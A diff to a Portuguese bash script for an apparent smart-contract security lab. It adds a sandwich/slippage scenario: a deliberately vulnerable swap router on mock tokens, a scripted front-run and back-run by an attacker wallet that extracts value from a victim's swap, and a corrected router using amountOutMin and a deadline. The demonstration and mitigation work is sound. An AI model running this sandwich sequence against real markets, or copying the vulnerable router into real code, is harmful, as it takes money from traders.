@@ -116,14 +116,16 @@ init_targets() {
   VTOKEN=""
   TARGET[replay]="" # idem: o cofre e implantado por quem prepara a vitima
   TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
-  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  TARGET[sandwich]=""  # roteador vulneravel/corrigido do mercado criado por quem prepara a vitima
+  SWAP_A=""; SWAP_B=""; SWAP_F=""
+  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault sandwich; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
 prepare() {
   local k="$1" w x v t l
   pick_wallet || return 0; w="$PICKED"
-  if [ "$k" = vault ]; then x=0; v=0  # o deposito do vault e em tokens (mint aberto), nao em ETH
+  if [ "$k" = vault ] || [ "$k" = sandwich ]; then x=0; v=0  # o deposito do vault e em tokens (mint aberto), nao em ETH
   else ask_eth || return 0; x="$ASKED"; v="$(cast to-wei "$x")"; fi
   case "$k" in
     reentrancy)
@@ -136,12 +138,22 @@ prepare() {
     vault) # token + vault vulneravel; a wallet escolhida sera a vitima (depositante)
       VTOKEN="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token do cofre" TKN)" || return 0
       t="$(deploy src/protocol/MiniVault.sol:MiniVaultVulnerable "$w" 0 "$VTOKEN")" || return 0 ;;
+    sandwich) # tokens A/B, fabrica, par com 100.000 de cada e o roteador vulneravel; a wallet escolhida sera a vitima (e LP)
+      SWAP_A="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token A" TKA)" || return 0
+      SWAP_B="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token B" TKB)" || return 0
+      SWAP_F="$(deploy src/protocol/MiniSwapFactory.sol:MiniSwapFactory "$w" 0)" || return 0
+      t="$(deploy src/protocol/MiniSwapRouter.sol:MiniSwapRouterVulnerable "$w" 0 "$SWAP_F")" || return 0
+      send "$w" "$SWAP_F" 'createPair(address,address)' "$SWAP_A" "$SWAP_B" >/dev/null || return 0
+      local liq; liq="$(cast to-wei 100000)"
+      for x in "$SWAP_A" "$SWAP_B"; do send "$w" "$x" 'mint(address,uint256)' "$w" "$liq" >/dev/null; send "$w" "$x" 'approve(address,uint256)' "$t" "$liq" >/dev/null; done
+      send "$w" "$t" 'addLiquidity(address,address,uint256,uint256,address)' "$SWAP_A" "$SWAP_B" "$liq" "$liq" "$w" >/dev/null || return 0 ;;
     proxy) # deploy do dev: logica + proxy com fundos; initialize() ainda NAO chamado (a janela do ataque)
       l="$(deploy src/vulnerable/UninitializedProxy.sol:VaultLogic "$w" 0)" || return 0
       t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
   esac
   TARGET[$k]="$t"; VICTIM[$k]="$w"; KIND[$k]=vulneravel
-  if [ "$k" = vault ]; then echo "  Vault pronto: $t (token $VTOKEN). A wallet $w sera a vitima (depositante)."
+  if [ "$k" = sandwich ]; then echo "  Mercado pronto: roteador $t (A=$SWAP_A, B=$SWAP_B, pool 100.000/100.000). A wallet $w sera a vitima (troca 10.000 A)."
+  elif [ "$k" = vault ]; then echo "  Vault pronto: $t (token $VTOKEN). A wallet $w sera a vitima (depositante)."
   else echo "  Vitima pronta: contrato $t com $x ETH de $w (saldo da wallet agora: $(eth "$w"))"; fi
 }
 
@@ -279,6 +291,32 @@ atk_vault() {
   echo "  Eve DEPOIS: $(tkn "$ATTACKER") TKN (antes: $eve0) | vitima: $(tkn "$v") TKN | vault: $(tkn "$t") TKN"
 }
 
+atk_sandwich() {
+  mark critica "Ataque: sanduiche / slippage" "iniciado pelo demo.sh"
+  local g0 r="${TARGET[sandwich]}" v="${VICTIM[sandwich]}" vi ev q min dl=99999999999 got a0 a1
+  [ -n "$r" ] && [ -n "$SWAP_A" ] || { echo "  Sem mercado: use 1) Preparar vitima (a wallet escolhida implanta tokens, pool e roteador)."; return 0; }
+  vi="$(cast to-wei 10000)"; ev="$(cast to-wei 40000)"
+  echo "  Alvo (${KIND[sandwich]}): roteador $r | vitima: $v | Eve = atacante ($ATTACKER)"
+  send "$v" "$SWAP_A" 'mint(address,uint256)' "$v" "$vi" >/dev/null; send "$ATTACKER_KEY" "$SWAP_A" 'mint(address,uint256)' "$ATTACKER" "$ev" >/dev/null
+  for x in "$SWAP_A" "$SWAP_B"; do send "$ATTACKER_KEY" "$x" 'approve(address,uint256)' "$r" "$(cast max-uint)" >/dev/null; done
+  send "$v" "$SWAP_A" 'approve(address,uint256)' "$r" "$vi" >/dev/null
+  q="$(cast call "$r" 'quote(address,address,uint256)(uint256)' "$SWAP_A" "$SWAP_B" "$vi" --rpc-url "$RPC_URL" | awk '{print $1}')"; min="$(echo "$q*98/100" | bc)"
+  a0="$(tkn_of "$SWAP_A" "$ATTACKER")"
+  echo "  Cotacao justa: 10000 A -> $(cast format-units "$q" 18 | cut -c1-9) B; a vitima aceita no minimo 98% disso."
+  echo "  1) Eve compra B com 40.000 A ANTES da vitima (front-run): o preco de B sobe"
+  send "$ATTACKER_KEY" "$r" 'swapExactTokensForTokens(uint256,uint256,address,address,address,uint256)' "$ev" 0 "$SWAP_A" "$SWAP_B" "$ATTACKER" "$dl" || true
+  g0="$(cast call "$SWAP_B" 'balanceOf(address)(uint256)' "$v" --rpc-url "$RPC_URL" | awk '{print $1}')"
+  echo "  2) A vitima troca 10.000 A com minOut (98% da cotacao):"
+  send "$v" "$r" 'swapExactTokensForTokens(uint256,uint256,address,address,address,uint256)' "$vi" "$min" "$SWAP_A" "$SWAP_B" "$v" "$dl" || true
+  got="$(echo "$(cast call "$SWAP_B" 'balanceOf(address)(uint256)' "$v" --rpc-url "$RPC_URL" | awk '{print $1}') - $g0" | bc)"
+  echo "     vitima recebeu $(cast format-units "$got" 18 | cut -c1-9) B (minimo aceito: $(cast format-units "$min" 18 | cut -c1-9) B; 0 = a troca reverteu e ela manteve os A)"
+  echo "  3) Eve vende todo o B de volta (back-run):"
+  send "$ATTACKER_KEY" "$r" 'swapExactTokensForTokens(uint256,uint256,address,address,address,uint256)' "$(cast call "$SWAP_B" 'balanceOf(address)(uint256)' "$ATTACKER" --rpc-url "$RPC_URL" | awk '{print $1}')" 0 "$SWAP_B" "$SWAP_A" "$ATTACKER" "$dl" || true
+  a1="$(tkn_of "$SWAP_A" "$ATTACKER")"
+  echo "  Eve: $a0 A -> $a1 A (vulneravel: lucro tirado da vitima; corrigido: prejuizo em taxas)"
+}
+tkn_of() { printf '%.2f' "$(cast format-units "$(cast call "$1" 'balanceOf(address)(uint256)' "$2" --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
+
 # --- 3) Corrigir: implantar a versao corrigida e migrar os fundos ---------------
 fix() {
   mark info "Correcao aplicada" "versao corrigida implantada pelo demo.sh"
@@ -317,6 +355,10 @@ fix() {
       if [ "$v" = 0 ]; then v="$(cast to-wei 5)"; echo "     Reabastecendo o cofre corrigido com 5 ETH novos, para o teste ter o que proteger."; fi
       echo "  2) Implanta o cofre corrigido (digest com chainId + endereco + nonce)..."
       new="$(deploy src/fixed/SignatureReplayVaultFixed.sol:SignatureReplayVaultFixed "$w" "$v" "$(account_addr 6)")" || return 0 ;;
+    sandwich)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      echo "  Implanta o roteador corrigido (amountOutMin + deadline) sobre a MESMA fabrica e o MESMO pool."
+      new="$(deploy src/protocol/MiniSwapRouter.sol:MiniSwapRouter "$w" 0 "$SWAP_F")" || return 0 ;;
     proxy)
       [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
       v="$(cast balance "$old" --rpc-url "$RPC_URL")"
@@ -389,6 +431,7 @@ while true; do
  6) Proxy nao inicializado (initialize() aberto)
  7) Replay de assinatura  (mesma assinatura, varios saques)
  8) Inflacao do 1o depositor (vault de cotas)
+ 9) Sanduiche / slippage   (troca sanduichada por MEV)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -403,6 +446,7 @@ EOF
     6) submenu proxy "PROXY NAO INICIALIZADO" atk_proxy ;;
     7) submenu replay "REPLAY DE ASSINATURA" atk_replay ;;
     8) submenu vault "INFLACAO DO 1o DEPOSITANTE" atk_vault ;;
+    9) submenu sandwich "SANDUICHE / SLIPPAGE" atk_sandwich ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
